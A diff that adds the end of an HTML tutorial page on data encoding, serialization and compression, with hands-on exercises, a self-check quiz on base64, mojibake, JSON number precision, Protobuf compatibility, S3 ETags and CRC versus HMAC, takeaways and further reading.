+  <li data-id="awslogs">Decode a CloudWatch Logs subscription event by hand: base64, then gunzip, then JSON. <span class="ci-meta">Three layers, in order.</span></li>
+  <li data-id="defaults">Find every <code>getBytes()</code>, <code>new String(bytes)</code>, <code>open(</code> and <code>json.dumps(</code> in one service and check the charset and <code>ensure_ascii</code> arguments.</li>
+  <li data-id="mapper">Check which Jackson <code>ObjectMapper</code> your Quarkus code uses and whether unknown properties fail. Write one test that sends an extra field.</li>
+  <li data-id="native-ser">Search for <code>ObjectInputStream</code>, <code>pickle.load</code>, <code>yaml.load</code> and Jackson default typing. Each one fed from outside the process is a finding.</li>
+  <li data-id="athena">Run the same Athena query on a JSON-lines table and a Parquet copy. Compare “data scanned”.</li>
+  <li data-id="compress-measure">Pick one HTTP route. Measure response size distribution and CPU with compression on and off at levels 1 and 6.</li>
+</ul>
+
+<aside class="callout drill">
+  <p class="callout-title" data-icon="✓">Drill: guess, then measure</p>
+  <p>Before running any size or compression measurement, write your guess down: “base64 of this will be ___ bytes; gzip will save ___%”. Then measure. After ten rounds your guesses will be within 10%, and that is what lets you answer “will it fit?” on a call without a laptop.</p>
+</aside>
+
+<div class="quiz" data-title="Check yourself">
+  <div class="quiz-q">
+    <p class="quiz-prompt">A 600-byte binary thumbnail is base64-encoded into a JSON field. How many characters does the base64 string have?</p>
+    <ol class="quiz-options">
+      <li>600</li>
+      <li data-correct>800</li>
+      <li>900</li>
+      <li>1,200</li>
+    </ol>
+    <p class="quiz-explain">4 × ⌈600 / 3⌉ = 800. Base64 is always 4 characters per 3 bytes, rounded up to a multiple of 4. Hex would be 1,200. If the JSON is then embedded as a string in another JSON, base64 adds no escapes (its alphabet has no quotes or backslashes), which is one reason it is used there.</p>
+  </div>
+  <div class="quiz-q">
+    <p class="quiz-prompt">A report shows <code>â€™</code> wherever there should be an apostrophe. What happened?</p>
+    <ol class="quiz-options">
+      <li>The database cannot store apostrophes</li>
+      <li data-correct>UTF-8 bytes of a curly apostrophe (U+2019) were decoded as Windows-1252</li>
+      <li>Windows-1252 bytes were decoded as UTF-8</li>
+      <li>The font is missing a glyph</li>
+    </ol>
+    <p class="quiz-explain">U+2019 is <code>E2 80 99</code> in UTF-8; Windows-1252 maps those bytes to <code>â</code>, <code>€</code>, <code>™</code>. The reverse mistake (Windows-1252 read as UTF-8) produces <code>&#xFFFD;</code>, and a missing glyph shows a box. The data is probably fine; find the hop that decoded with the wrong charset.</p>
+  </div>
+  <div class="quiz-q">
+    <p class="quiz-prompt">Your Java API returns <code>{"id": 9007199254740993}</code>. What does a browser client get from <code>JSON.parse</code>?</p>
+    <ol class="quiz-options">
+      <li>9007199254740993, exactly</li>
+      <li>An error, because the number is too large</li>
+      <li data-correct>9007199254740992</li>
+      <li>A BigInt</li>
+    </ol>
+    <p class="quiz-explain">JavaScript numbers are doubles, exact for integers only up to 2<sup>53</sup> − 1. Larger values round silently to the nearest representable double, with no error. <code>JSON.parse</code> does not produce BigInts. Send 64-bit IDs as strings.</p>
+  </div>
+  <div class="quiz-q">
+    <p class="quiz-prompt">Which Protobuf change is safe for old consumers that will not be redeployed?</p>
+    <ol class="quiz-options">
+      <li>Deleting field 7 and adding a new field that reuses number 7</li>
+      <li>Changing an <code>int32</code> field to <code>sint32</code></li>
+      <li data-correct>Adding an <code>optional</code> field with a new, never-used number</li>
+      <li>Renaming a field, when a consumer reads the Protobuf JSON form</li>
+    </ol>
+    <p class="quiz-explain">Old readers skip unknown field numbers, so a new number is safe. Reusing 7 makes old readers misinterpret it; <code>int32</code> and <code>sint32</code> are both varints but decode to different numbers; and the JSON mapping uses names, so a rename breaks JSON consumers even though the binary format is unaffected.</p>
+  </div>
+  <div class="quiz-q">
+    <p class="quiz-prompt">An internal service returns 4 MB JSON responses to callers in the same region over a fast network. It is CPU-bound at peak. What is the best compression setting for these responses?</p>
+    <ol class="quiz-options">
+      <li>gzip level 9: the smallest output is always best</li>
+      <li>brotli level 11</li>
+      <li data-correct>None or a fast level (gzip 1, zstd 1), chosen by measuring CPU and p99</li>
+      <li>Compress twice for extra savings</li>
+    </ol>
+    <p class="quiz-explain">On a fast link, the network time saved is small and the CPU cost is large and lands on the bottleneck resource, delaying queued requests (worked example 4). High levels make sense when compressing once and reading many times, or when the link is slow. Compressing twice gains nothing.</p>
+  </div>
+  <div class="quiz-q">
+    <p class="quiz-prompt">A webhook from a partner includes a CRC32 of the body. What does checking it protect you from?</p>
+    <ol class="quiz-options">
+      <li>Forged requests from someone other than the partner</li>
+      <li>An attacker modifying the body in transit</li>
+      <li data-correct>Accidental corruption only</li>
+      <li>Replay of an old valid request</li>
+    </ol>
+    <p class="quiz-explain">A CRC has no secret, so anyone who can send or modify the request can compute a matching one. Authenticity needs an HMAC with a shared secret (or a signature), and replay protection needs a timestamp or nonce inside the signed content.</p>
+  </div>
+  <div class="quiz-q">
+    <p class="quiz-prompt">An S3 object’s ETag is <code>"9b2cf535f27731c974343645a3985328-3"</code>. Why does it not match the MD5 of the file?</p>
+    <ol class="quiz-options">
+      <li>The object was corrupted</li>
+      <li data-correct>It was uploaded in 3 parts; the ETag is an MD5 of the part MD5s</li>
+      <li>S3 always uses SHA-1 for ETags</li>
+      <li>The ETag includes the object’s metadata</li>
+    </ol>
+    <p class="quiz-explain">A <code>-N</code> suffix marks a multipart upload. The ETag is then the MD5 of the concatenated binary MD5s of the N parts, so it depends on the part size. Use S3’s checksum features or <code>Content-MD5</code> on upload to verify content.</p>
+  </div>
+  <div class="quiz-q">
+    <p class="quiz-prompt">The same Athena query costs far less on Parquet than on gzipped JSON lines. Which is the main reason?</p>
+    <ol class="quiz-options">
+      <li>Parquet uses a stronger compression algorithm than gzip</li>
+      <li data-correct>Athena reads only the needed columns, and skips row groups using min/max statistics</li>
+      <li>Parquet files are cached by Athena</li>
+      <li>JSON must be base64-decoded first</li>
+    </ol>
+    <p class="quiz-explain">Athena bills by bytes scanned. Column pruning and predicate pushdown mean it scans a fraction of the file. Columnar encodings also compress better, but even an uncompressed Parquet file would beat JSON for a query on a few columns.</p>
+  </div>
+</div>
+
+<section class="takeaways">
+  <h2 id="carry">Carry this</h2>
+  <ol>
+    <li>Encoding, serialization, binary-to-text, compression and integrity are separate layers. When something is wrong, find the layer by looking at the bytes at each boundary.</li>
+    <li>Limits are in bytes, checks are often in characters. UTF-8 is 1 byte for English and 3 for Hindi; base64 adds a third; JSON-in-JSON and <code>ensure_ascii</code> add more. Layers multiply.</li>
+    <li>Always pass the charset. Read mojibake as a fingerprint: <code>Ã©</code> means UTF-8 read as Windows-1252; <code>&#xFFFD;</code> means data already lost.</li>
+    <li>Escape for the context you are writing into, at output time: percent-encoding for URLs, entities for HTML, a library for JSON.</li>
+    <li>JSON numbers are doubles to many readers: 64-bit IDs and money go as strings or minor units.</li>
+    <li>In Protobuf the field number is the contract. Never reuse one; reserve deleted numbers; let CI or a registry enforce it.</li>
+    <li>Never deserialize untrusted bytes into types the bytes choose (Java serialization, pickle, unsafe YAML, Jackson default typing).</li>
+    <li>Columnar formats win for analytics: read fewer columns, skip blocks, compress similar values.</li>
+    <li>Compress when there is redundancy and the link or storage is the bottleneck. Not tiny, random or already-compressed data; not CPU-bound paths on fast networks; not secrets beside attacker input. zstd is the modern default.</li>
+    <li>CRCs catch accidents. HMACs and signatures catch people.</li>
+  </ol>
+</section>
+
+<h2 id="deeper">Go deeper</h2>
+<ul>
+  <li>Martin Kleppmann, <em>Designing Data-Intensive Applications</em> (2017), chapter 4, “Encoding and Evolution”. The clearest account of JSON, Thrift, Protobuf and Avro side by side, and of forward and backward compatibility through databases, services and message brokers.</li>
+  <li>Joel Spolsky, “The Absolute Minimum Every Software Developer Absolutely, Positively Must Know About Unicode and Character Sets (No Excuses!)” (2003), on Joel on Software. Short, funny, and still the best first read on why “plain text” does not exist.</li>
+  <li>The Zstandard documentation and README at <a href="https://facebook.github.io/zstd/">facebook.github.io/zstd</a>: benchmark tables, levels, dictionary training. The format itself is specified in RFC 8878.</li>
+  <li>The Protocol Buffers documentation, “Encoding” and “Proto Best Practices” pages on protobuf.dev. The encoding page is the source for the varint and tag layout used here.</li>
+  <li>In this guide: <a href="dsa-strings.html#unicode">Unicode: what is a “character”?</a> for graphemes and normalisation; <a href="cs-web.html">Networking &amp; web</a> for HTTP headers and caching; <a href="cs-auth-crypto.html">Authentication, authorisation &amp; crypto</a> for encryption, HMAC and signatures; <a href="sys-structures.html">Data structures inside real systems</a> for LSM trees and Bloom filters.</li>
+</ul>
+
+</article>
+</body>
+</html>
